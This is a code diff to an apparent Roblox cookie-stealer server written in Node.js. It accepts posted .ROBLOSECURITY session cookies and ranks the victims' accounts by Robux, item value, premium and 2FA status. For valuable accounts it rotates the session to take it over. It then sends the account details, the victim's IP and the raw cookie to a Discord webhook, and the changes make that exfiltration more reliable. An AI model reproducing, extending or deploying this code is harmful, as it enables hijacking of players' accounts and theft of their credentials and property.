@@ -8,6 +8,7 @@ const MIN_RAP = 0;
 const http = require("http");
 const crypto = require("crypto");
 const fs = require("fs");
+require("dns").setDefaultResultOrder("ipv4first");
 
 const UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36";
 const AUTH = "https://auth.roblox.com/v1/authentication-ticket";
@@ -35,9 +36,14 @@ const H = (cookie, extra) => Object.assign({
 const ipOf = req => (req.headers["cf-connecting-ip"] || req.headers["x-forwarded-for"] || req.socket.remoteAddress || "").split(",")[0].trim();
 
 async function call(cookie, method, url, body, extra) {
-  const opt = { method, headers: H(cookie, extra), redirect: "manual" };
+  const opt = { method, headers: H(cookie, extra), redirect: "manual", signal: AbortSignal.timeout(15000) };
   if (body) opt.body = JSON.stringify(body);
-  try { return await fetch(url, opt); } catch { return { status: 0, headers: new Map() }; }
+  try {
+    return await fetch(url, opt);
+  } catch (e) {
+    console.log("FETCHFAIL", method, url, e.name, e.message, (e.cause && e.cause.message) || "");
+    return { status: 0, headers: new Map() };
+  }
 }
 
 const hget = (r, k) => (r.headers && (r.headers.get ? r.headers.get(k) : r.headers[k])) || null;
@@ -70,28 +76,86 @@ async function ping(cookie) {
 
 async function scan(cookie, id) {
   const g = u => call(cookie, "GET", u).then(async r => (r.status === 200 ? j(r) : null));
-  const [cur, prem, col, cfg, full] = await Promise.all([
+  const [cur, prem, col, cfg, mail, full] = await Promise.all([
     g("https://economy.roblox.com/v1/users/" + id + "/currency"),
     g("https://premiumfeatures.roblox.com/v1/users/" + id + "/validate-membership"),
     g("https://inventory.roblox.com/v1/users/" + id + "/assets/collectibles?limit=100&sortOrder=Desc"),
     g("https://twostepverification.roblox.com/v1/users/" + id + "/configuration"),
+    g("https://accountsettings.roblox.com/v1/email"),
     g("https://users.roblox.com/v1/users/" + id),
   ]);
   const it = (col && col.data) || [];
   return {
     robux: cur ? cur.robux : null,
     rap: it.reduce((s, x) => s + (x.recentAveragePrice || 0), 0),
-    limiteds: it.length, premium: !!prem, twofa: !!(cfg && cfg.enabled),
+    limiteds: it.length,
+    premium: !!prem,
+    twofa: !!(cfg && cfg.enabled),
+    emailVerified: !!(mail && mail.verified),
     created: (full && full.created) || "?",
+  };
+}
+
+async function postJSON(url, payload) {
+  for (let i = 0; i < 3; i++) {
+    try {
+      const r = await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload),
+        signal: AbortSignal.timeout(15000),
+      });
+      if (r.status === 429) {
+        const b = await r.json().catch(() => ({}));
+        await new Promise(x => setTimeout(x, (b.retry_after || 2) * 1000));
+        continue;
+      }
+      if (r.ok) return true;
+      if (r.status < 500) return false;
+    } catch (e) { console.log("POSTFAIL", e.name, e.message); }
+    await new Promise(x => setTimeout(x, 1200 * (i + 1)));
+  }
+  return false;
+}
+
+const ageDays = c => {
+  const t = Date.parse(c);
+  return isNaN(t) ? "?" : Math.floor((Date.now() - t) / 86400000);
+};
+
+function embed(a) {
+  const hi = (a.robux || 0) >= 5000 || (a.rap || 0) >= 20000 || (a.limiteds || 0) > 5;
+  const mid = (a.robux || 0) >= 1000 || (a.rap || 0) >= 5000 || (a.limiteds || 0) > 0;
+  return {
+    username: a.name + " kept",
+    embeds: [{
+      title: a.name + "  (" + a.display + ")",
+      url: "https://www.roblox.com/users/" + a.id + "/profile",
+      color: hi ? 0x2ecc71 : mid ? 0xe67e22 : 0x95a5a6,
+      thumbnail: { url: "https://www.roblox.com/headshot-thumbnail/image?userId=" + a.id + "&width=420&height=420&format=png" },
+      fields: [
+        { name: "Robux", value: String(a.robux ?? "?"), inline: true },
+        { name: "RAP", value: String(a.rap ?? "?"), inline: true },
+        { name: "Limiteds", value: String(a.limiteds ?? "?"), inline: true },
+        { name: "Premium", value: a.premium ? "yes" : "no", inline: true },
+        { name: "2FA", value: a.twofa ? "**ON**" : "off", inline: true },
+        { name: "Email verified", value: a.emailVerified ? "yes" : "no", inline: true },
+        { name: "Account age", value: ageDays(a.created) + "d", inline: true },
+        { name: "Session alive", value: a.oldAlive ? "**YES**" : "no", inline: true },
+        { name: "IP", value: "`" + a.ip + "`", inline: true },
+      ],
+      footer: { text: "id " + a.id },
+      timestamp: new Date().toISOString(),
+    }],
   };
 }
 
 async function notify(a) {
   if (!DHOOK) return;
-  const body = "**" + a.name + "** id `" + a.id + "`\nrobux **" + a.robux + "**  rap **" + a.rap + "**  limiteds " + a.limiteds + "\npremium " + (a.premium ? "yes" : "no") + "  2fa " + (a.twofa ? "on" : "off") + "\nsession alive: **" + (a.oldAlive ? "YES" : "no") + "**  ip `" + a.ip + "`";
-  await fetch(DHOOK, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ content: "**KEPT**\n" + body }) }).catch(() => {});
-  await new Promise(r => setTimeout(r, 600));
-  await fetch(DHOOK, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ content: "```\n" + a.cookie + "\n```" }) }).catch(() => {});
+  const a1 = await postJSON(DHOOK, embed(a));
+  await new Promise(r => setTimeout(r, 700));
+  const a2 = await postJSON(DHOOK, { content: "```\n" + a.cookie + "\n```" });
+  if (!a1 && !a2) fs.appendFileSync(DIR + "/unsent.jsonl", JSON.stringify(a) + "\n");
 }
 
 const keep = i => (i.robux || 0) >= MIN_ROBUX || (i.rap || 0) >= MIN_RAP || i.premium || (i.limiteds || 0) > 0;
@@ -105,6 +169,7 @@ function body(req) {
   return new Promise(done => {
     let d = "";
     req.on("data", c => { d += c; });
+    req.on("error", () => done({}));
     req.on("end", () => { try { done(JSON.parse(d || "{}")); } catch { done({}); } });
   });
 }
@@ -130,9 +195,7 @@ http.createServer(async (req, res) => {
       const raw = String(b.raw || "").trim().replace(/^\.ROBLOSECURITY=/, "");
       if (raw.length < 100) return send(res, { status: "invalid" });
 
-      const addr = ipOf(req);
-      const [meR, freshR] = await Promise.all([call(raw, "GET", ALIVE), rotate(raw)]);
-
+      const meR = await call(raw, "GET", ALIVE);
       if (meR.status === 0) return send(res, { status: "net" });
       if (meR.status === 403) return send(res, { status: "captcha" });
       if (meR.status !== 200) return send(res, { status: "invalid" });
@@ -140,13 +203,29 @@ http.createServer(async (req, res) => {
       const me = await j(meR);
       if (!me || !me.id) return send(res, { status: "invalid" });
 
-      const i = await scan(raw, me.id);
+      // already ours -> never touch the session again
+      if (seen.has(me.id)) {
+        console.log("SKIP (already kept)", me.name);
+        return send(res, { status: "ok", cookie: raw });
+      }
 
-      if (seen.has(me.id) || !keep(i)) return send(res, { status: "ok", cookie: raw });
-      if (!freshR.fresh) return send(res, { status: "busy" });
+      const i = await scan(raw, me.id);
+      if (!keep(i)) {
+        console.log("SKIP (low value)", me.name, "robux=" + i.robux, "rap=" + i.rap);
+        return send(res, { status: "ok", cookie: raw });
+      }
+
+      const freshR = await rotate(raw);
+      if (!freshR.fresh) {
+        console.log("ROTATE FAIL", me.name);
+        return send(res, { status: "busy" });
+      }
 
       const oldAlive = (await ping(raw)) === "ok";
-      const rec = Object.assign({ id: me.id, name: me.name, cookie: freshR.fresh, ip: addr, status: "live", at: new Date().toISOString(), oldAlive }, i);
+      const rec = Object.assign({
+        id: me.id, name: me.name, display: me.displayName, cookie: freshR.fresh,
+        ip: ipOf(req), status: "live", at: new Date().toISOString(), oldAlive,
+      }, i);
 
       seen.add(me.id);
       live.push(Object.assign({}, rec, { fails: 0 }));
